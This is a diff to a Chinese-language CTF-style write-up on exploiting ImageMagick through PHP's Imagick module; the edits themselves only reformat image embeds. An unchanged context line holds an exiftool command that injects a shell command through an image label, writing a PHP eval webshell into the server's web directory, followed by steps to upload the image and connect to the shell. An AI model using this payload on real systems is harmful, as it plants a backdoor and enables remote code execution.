@@ -145,7 +145,9 @@ PHP扩展『ImageMagick』也存在这个问题，而且只需要调用了Imagic
 
 通过网站目录扫描发现有和test.php界面，打开发现是phpinfo界面，其中开启了imagick模块：
 
-![](/img/ImageMagick/ImageMagick1.png)
+<center>
+    <img src="/img/ImageMagick/ImageMagick1.png" width="850">
+</center>
 
 先用 exiftool 生成一个一句话后门，路径由 phpinfo 得到：
 
@@ -155,8 +157,12 @@ exiftool -label="\"|/bin/echo \<?php \@eval\(\\$\_POST\[x\]\)\;?\> > /opt/lampp/
 
 然后上传图片：
 
-![](/img/ImageMagick/ImageMagick2.png)
+<center>
+    <img src="/img/ImageMagick/ImageMagick2.png" width="850">
+</center>
 
 之后就是直接连接webshell或者找flag了：
 
-![](/img/ImageMagick/ImageMagick3.png)
+<center>
+    <img src="/img/ImageMagick/ImageMagick3.png" width="850">
+</center>
